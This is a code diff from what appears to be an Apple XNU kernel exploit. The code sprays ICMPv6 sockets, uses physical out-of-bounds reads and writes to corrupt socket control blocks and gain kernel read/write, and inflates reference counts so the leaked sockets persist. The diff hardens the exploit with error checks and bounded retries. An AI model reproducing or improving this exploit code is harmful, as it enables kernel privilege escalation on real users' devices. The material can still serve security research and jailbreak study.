@@ -4,10 +4,6 @@
 #include <netinet/icmp6.h>
 #include <netinet/in.h>
 #include <pthread.h>
-#include <pthread/qos.h>
-
-// 一键开关：改成 0 即关闭 QoS trick，做单变量对照
-#define DS_ENABLE_QOS_TRICK 1
 #include <stdlib.h>
 #include <string.h>
 #include <sys/fileport.h>
@@ -18,7 +14,7 @@
 #include "phys_oob.h"
 #include "utils.h"
 
-void krw_sockets_leak_forever(void) {
+bool krw_sockets_leak_forever(void) {
     /*
      struct inpcb {
          decl_lck_mtx_data(, inpcb_mtx);
@@ -34,7 +30,8 @@ void krw_sockets_leak_forever(void) {
     uint64_t rw_socket_addr = early_kread64(g_ctx.rw_socket_pcb + g_ctx.offsets.inpcb_inp_socket);
     if (control_socket_addr == 0 || rw_socket_addr == 0) {
         LOG_ERR("couldn't find control_socket_addr || rw_socket_addr");
-        while (1);
+        KRW_FAIL(KERN_FAILURE);
+        return false;
     }
 
     offsets_t offsets = g_ctx.offsets;
@@ -44,28 +41,33 @@ void krw_sockets_leak_forever(void) {
 
     // increase ref count
     // so_usecount and so_retaincnt
-    early_kwrite64(control_socket_addr + offsets.socket_so_count, control_socket_so_count + 0x0000100100001001);
-    early_kwrite64(rw_socket_addr + offsets.socket_so_count, rw_socket_so_count + 0x0000100100001001);
+    if (!early_kwrite64(control_socket_addr + offsets.socket_so_count, control_socket_so_count + 0x0000100100001001)) {
+        return false;
+    }
+    if (!early_kwrite64(rw_socket_addr + offsets.socket_so_count, rw_socket_so_count + 0x0000100100001001)) {
+        return false;
+    }
 
-    early_kwrite64(g_ctx.rw_socket_pcb + offsets.inpcb_icmp6filt + 0x8, 0);
+    if (!early_kwrite64(g_ctx.rw_socket_pcb + offsets.inpcb_icmp6filt + 0x8, 0)) {
+        return false;
+    }
+    return true;
 }
 
 uint64_t spray_socket(void) {
-#if DS_ENABLE_QOS_TRICK
-    // 把线程 QoS 打到 background，让内核给该 socket 的 so_background_thread 打标，
-    // 拉长 free 与 remap 之间的竞态窗口（wh1te4ever trick）。
+    // NOTE:
+    // this will set so->so_background_thread to current thread
+    // allowing us to later retrieve our task/proc/...
+    // this is not part of the original exploit, but is useful to traverse to other objects
     pthread_set_qos_class_self_np(QOS_CLASS_BACKGROUND, 0);
-#endif
     // create socket icmpv6
     int fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
     if (fd < 0) {
         LOG_ERR("socket create failed");
         return UINT64_MAX;
     }
-#if DS_ENABLE_QOS_TRICK
     // reset thread qos
     pthread_set_qos_class_self_np(QOS_CLASS_USER_INITIATED, 0);
-#endif
 
     // turn socket into mach fileport
     mach_port_t output_socket_port = MACH_PORT_NULL;
@@ -101,7 +103,9 @@ void sockets_release(void) {
 kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_t seeking_offset, uint8_t* read_buffer, uint8_t* write_buffer, uint64_t target_inp_gencnt_list[MAX_SOCKETS_COUNT],
                                       size_t* target_inp_gencnt_count, bool do_read) {
     if (do_read) {
-        physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer);
+        if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
+            return KERN_FAILURE;
+        }
     }
 
     uint64_t search_start_idx = 0;
@@ -222,11 +226,15 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
             u_int32_t icmp6_filt[8];
         };
     */
-    while (true) {
+    for (int corrupt_try = 0; corrupt_try < 64; corrupt_try++) {
         // write
-        physical_oob_write_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer);
+        if (physical_oob_write_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer) != KERN_SUCCESS) {
+            return KERN_FAILURE;
+        }
         // read info back to check if we really corrupted
-        physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer);
+        if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
+            return KERN_FAILURE;
+        }
         uint64_t new_icmp6filter = 0;
         memcpy(&new_icmp6filter, read_buffer + pcb_start_offset + offsets.inpcb_icmp6filt, sizeof(new_icmp6filter));
         if (new_icmp6filter == inp_list_next_pointer + offsets.inpcb_icmp6filt) {
